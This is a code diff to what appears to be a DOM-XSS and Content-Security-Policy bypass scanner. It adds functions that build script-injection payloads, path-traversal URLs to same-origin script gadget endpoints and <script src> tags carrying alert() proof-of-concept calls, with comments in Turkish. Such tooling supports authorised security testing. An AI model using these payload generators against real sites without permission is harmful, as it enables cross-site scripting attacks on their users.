@@ -2218,6 +2218,11 @@ class Engine:
                 lead["trigger"] = "interaction"
             pls = domtaint.exploit_payloads(h["sink"], h.get("snippet", ""),
                                             h.get("canary", ""), m)
+            if h.get("trav"):
+                pls = _trav_payloads(page_url, h["trav"], m)
+                lead["note"] = ("betik adresi sabit bir yolun ardina ekleniyor (%s); ../ ile "
+                                "ayni kokte parametresini betik icine yazan uca gidilir"
+                                % h["trav"][-60:])
             if src[0] == "p":
                 pls = [x.replace("alert(/%s/.source)" % m, "alert('%s')" % m) for x in pls]
             if h.get("keep"):
@@ -2515,6 +2520,21 @@ def _attr_gadget_payloads(names, m):
     return out
 
 
+def _trav_payloads(page_url, pre, m):
+    try:
+        host = urlsplit(page_url).netloc.lower()
+    except ValueError:
+        return []
+    call = "alert(/%s/.source)" % m
+    up = "../" * max(0, pre.count("/") - (1 if pre.startswith("/") else 0))
+    out = []
+    for path, name, forms in transport.js_gadgets(host)[:GADGET_MAX]:
+        for form in forms[:3]:
+            out.append("%s%s?%s=%s" % (up, path.lstrip("/"), quote(name, safe=""),
+                                       form.replace("CALL", call)))
+    return out
+
+
 def _csp_candidates(seen, f, m):
     d = _csp_directives(seen[-1])
     src = d.get("script-src-elem") or d.get("script-src") or d.get("default-src")
@@ -2550,6 +2570,11 @@ def _csp_candidates(seen, f, m):
         for path, name in (_GADGETS.get(host) or [])[:GADGET_MAX]:
             add('<script src="%s?%s=%s//"></script>' % (path, quote(name, safe=""), call),
                 "ayni kokte betik donduren uc: %s?%s=" % (path, name))
+        for path, name, forms in transport.js_gadgets(host)[:GADGET_MAX]:
+            for form in forms[:3]:
+                add('<script src="%s?%s=%s"></script>' % (
+                    path, quote(name, safe=""), form.replace("CALL", call)),
+                    "ayni kokte parametresini betik icine yazan uc: %s?%s=" % (path, name))
     if "'unsafe-inline'" in low and not first and "'strict-dynamic'" not in low:
         return out
     return out
